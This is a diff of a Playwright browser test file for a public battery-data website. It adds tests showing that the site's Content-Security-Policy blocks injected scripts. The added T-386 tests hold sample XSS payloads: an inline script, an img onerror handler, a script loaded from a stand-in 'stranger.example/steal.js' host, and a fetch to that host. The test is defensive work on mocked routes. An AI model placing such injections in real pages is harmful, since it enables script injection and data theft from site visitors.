@@ -1,5 +1,5 @@
-"""T-369 to T-372: the public site in a real browser (D-103), at the size of a computer and of
-a phone, with the made-up state of `site_samples` (never real data, T-14).
+"""T-369 to T-372 and T-386: the public site in a real browser (D-103, D-105), at the size of a
+computer and of a phone, with the made-up state of `site_samples` (never real data, T-14).
 
 The browser is the Chrome of the machine: the one of GitHub's runners, or the Chromium that
 `BROWSER_PATH` names. Nothing is downloaded, and no page may ask another site for anything.
@@ -19,7 +19,7 @@ from pathlib import Path
 from typing import Any
 
 import pytest
-from playwright.sync_api import Browser, Page, Request, sync_playwright
+from playwright.sync_api import Browser, Page, Request, Route, expect, sync_playwright
 
 from electricity_battery.battery.model import Battery
 from electricity_battery.live.state import LiveStore
@@ -256,9 +256,7 @@ def test_t371_the_diary_opens_days_and_changes_month(
             press('.month:visible a.arrow[href="#m-2026-12"]')
             assert shown.all_text_contents() == ["December 2026"]
             press('.days a[href="days/2026-12-29.html"]')
-            page.wait_for_function(
-                "document.querySelector('.day h3').textContent == 'Tuesday 29 December'"
-            )
+            expect(page.locator(".day h3")).to_have_text("Tuesday 29 December")
             assert page.url.endswith("day-by-day.html")
             assert "Who won on 29 December?" in page.locator(".winners").inner_text()
             assert page.locator("[aria-current=true]").count() == 1
@@ -279,9 +277,7 @@ def test_t371_the_diary_opens_days_and_changes_month(
             assert page.locator(".tip").inner_text().startswith("10:00")
             # The keyboard opens a day too, and one that cannot be read opens its page.
             page.locator('.days a[href="days/2026-12-28.html"]').press("Enter")
-            page.wait_for_function(
-                "document.querySelector('.day h3').textContent == 'Monday 28 December'"
-            )
+            expect(page.locator(".day h3")).to_have_text("Monday 28 December")
     # Without JavaScript every month is there and a battery is a link to its page.
     with opened(browser, address, PHONE, java_script_enabled=False) as page:
         page.goto(f"{address}/day-by-day.html")
@@ -401,3 +397,73 @@ def test_t372_every_word_can_be_read_on_what_is_behind_it(address: str, browser:
             found = page.evaluate(CONTRAST)
             assert len(found) == 1
             assert re.match(r"faint: 1\.\d", found[0])
+
+
+# ---------------------------------------------------------------- T-386
+
+STRANGER = "https://stranger.example"
+# What someone would try to slip into a page: a script written in it, one that waits for a
+# picture that fails, and one of another site.
+SLIPPED = f"""<script>window.slipped = ["inside"];</script>
+<img src="data:," onerror="(window.slipped ??= []).push('picture')">
+<script src="{STRANGER}/steal.js"></script></body>"""
+ASK = f"""() => fetch("{STRANGER}/visits").then(() => "sent", () => "refused")"""
+
+
+# T-386
+def test_t386_with_the_content_rule_the_site_works_the_same(
+    folder: Path, address: str, browser: Browser
+) -> None:
+    """`opened` fails with any warning of the browser, and a block of the rule is one."""
+    with opened(browser, address, COMPUTER) as page:
+        for path in sorted(folder.rglob("*.html")):
+            name = path.relative_to(folder).as_posix()
+            page.goto(f"{address}/{name}", wait_until="networkidle")
+            assert page.evaluate("document.fonts.ready.then(f => f.status)") == "loaded"
+            assert page.locator("meta[http-equiv=Content-Security-Policy]").count() == 1, name
+        page.goto(f"{address}/day-by-day.html")
+        page.click('.month:visible .days a[href="days/2027-01-02.html"]')
+        expect(page.locator(".day h3")).to_have_text("Saturday 2 January")
+        page.goto(f"{address}/beat-the-model.html")
+        page.click("text=Show me an example")
+        page.click(".switch")
+        assert page.locator(".result .real").count() == 1
+
+
+# T-386
+@pytest.mark.parametrize("name", ["index.html", "beat-the-model.html", "days/2026-12-29.html"])
+def test_t386_a_slipped_script_does_not_run_and_nothing_is_told_to_a_stranger(
+    folder: Path, address: str, browser: Browser, name: str
+) -> None:
+    good = (folder / name).read_text()
+    rule = re.search(r'<meta http-equiv="Content-Security-Policy"[^>]*>', good)
+    assert rule
+    attacked = good.replace("</body>", SLIPPED)
+    assert attacked != good
+
+    def visit(html: str) -> tuple[list[str], str, list[str]]:
+        page = browser.new_page()
+        told: list[str] = []
+
+        def stranger(route: Route) -> None:
+            told.append(route.request.url.removeprefix(STRANGER))
+            route.fulfill(
+                body="(window.slipped ??= []).push('stranger')",
+                content_type="text/javascript",
+                headers={"Access-Control-Allow-Origin": "*"},
+            )
+
+        page.route(f"{STRANGER}/**", stranger)
+        page.route(f"{address}/{name}", lambda route: route.fulfill(body=html))
+        page.goto(f"{address}/{name}", wait_until="networkidle")
+        ran = sorted(page.evaluate("window.slipped ?? []"))
+        answer: str = page.evaluate(ASK)
+        page.close()
+        return ran, answer, told
+
+    assert visit(attacked) == ([], "refused", [])
+    # Without the rule all of it works, so the test sees what it has to see.
+    ran, answer, told = visit(attacked.replace(rule[0], ""))
+    assert ran == ["inside", "picture", "stranger"]
+    assert answer == "sent"
+    assert told == ["/steal.js", "/visits"]
